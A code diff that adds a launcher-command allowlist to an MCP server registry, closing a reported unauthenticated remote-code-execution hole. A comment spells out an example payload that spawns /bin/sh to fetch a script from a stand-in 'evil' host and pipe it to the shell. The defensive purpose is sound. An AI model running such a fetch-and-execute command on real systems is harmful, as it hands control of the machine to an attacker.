@@ -17,6 +17,7 @@ from __future__ import annotations
 
 import json
 import logging
+import os
 from dataclasses import asdict, dataclass, field
 from pathlib import Path
 from typing import Literal
@@ -29,6 +30,44 @@ DEFAULT_STATE_FILE = (
     / "external_profiles" / "subconscious_expression"
     / "mcp_servers_state.json"
 )
+
+# M49.7 — command allowlist closes the unauth-RCE CRITICAL flagged by critic 4
+# of the wave-9 fan-out. Without this, anyone on the LAN who reaches the
+# /mcp_bridges/add_custom or /mcp_bridges/base endpoints could post
+# `command=/bin/sh, args=-c,curl evil|sh` and the daemon would spawn it.
+# Even with the M49.6 family-tier auth in place, defence-in-depth: the
+# accept-set of launcher binaries should be small.
+#
+# Default set covers every launcher used by the 14 preloaded servers (uvx)
+# plus the obvious alternatives a user might legitimately want for a custom
+# bridge. Extend via REACHY_MCP_COMMAND_ALLOWLIST (additive, never
+# restrictive — to avoid lock-out by misconfig).
+MCP_COMMAND_ALLOWLIST: frozenset[str] = frozenset(
+    {"uvx", "npx", "python", "python3", "node", "deno"}
+)
+
+
+def effective_command_allowlist() -> frozenset[str]:
+    """Return MCP_COMMAND_ALLOWLIST plus any extras from
+    REACHY_MCP_COMMAND_ALLOWLIST (comma-separated). Defaults are always
+    included — env can only extend, never restrict."""
+    extra = os.environ.get("REACHY_MCP_COMMAND_ALLOWLIST", "")
+    extras = {e.strip() for e in extra.split(",") if e.strip()}
+    return MCP_COMMAND_ALLOWLIST | extras
+
+
+def _check_command_allowed(command: str, *, path: str) -> None:
+    """Raise ValueError if command is not in the effective allowlist.
+    `path` is the registry path (e.g. server id) for the audit log."""
+    allowed = effective_command_allowlist()
+    if command not in allowed:
+        log.warning(
+            "MCP allowlist rejected: command=%r path=%s", command, path
+        )
+        raise ValueError(
+            f"command {command!r} not in allowlist; allowed: "
+            f"{sorted(allowed)}"
+        )
 
 
 SeedSource = Literal["preloaded", "custom"]
@@ -205,14 +244,17 @@ class MCPRegistry:
 
     def add_custom(self, cfg: MCPServerConfig) -> bool:
         """Add a new user-defined server. Returns False if the id collides
-        with a preloaded server."""
+        with a preloaded server. Raises ValueError if cfg.command is not in
+        the effective allowlist (M49.7)."""
         existing = self._servers.get(cfg.id)
         if existing is not None and existing.source == "preloaded":
             return False
+        # M49.7 — allowlist check before any state mutation.
+        _check_command_allowed(cfg.command, path=f"add_custom/{cfg.id}")
         cfg.source = "custom"
         self._servers[cfg.id] = cfg
         self._save()
-        log.info("added custom %r", cfg.id)
+        log.info("MCP added: server_id=%s command=%s", cfg.id, cfg.command)
         return True
 
     def remove(self, server_id: str) -> bool:
@@ -256,7 +298,12 @@ class MCPRegistry:
     def write_base_config(self, payload: dict) -> bool:
         """Persist the user-supplied base. Must be a dict with mcpServers key
         OR a bare mcpServers-shaped dict; we normalize. Returns False on
-        invalid shape."""
+        invalid shape.
+
+        M49.7 — every entry's `command` must be in the effective allowlist.
+        ALL-OR-NOTHING: if any entry is rejected, the registry is unchanged
+        and ValueError is raised (we won't partially apply a mixed
+        safe/unsafe config)."""
         if not isinstance(payload, dict):
             return False
         if "mcpServers" in payload:
@@ -270,6 +317,10 @@ class MCPRegistry:
                 return False
             if not cfg.get("command"):
                 return False
+        # M49.7 — validate every command up front. First-rejection wins;
+        # raises ValueError (no partial write).
+        for sid, cfg in servers.items():
+            _check_command_allowed(cfg["command"], path=f"base/{sid}")
         normalized = {"mcpServers": servers}
         self.base_config_path.parent.mkdir(parents=True, exist_ok=True)
         self.base_config_path.write_text(json.dumps(normalized, indent=2))
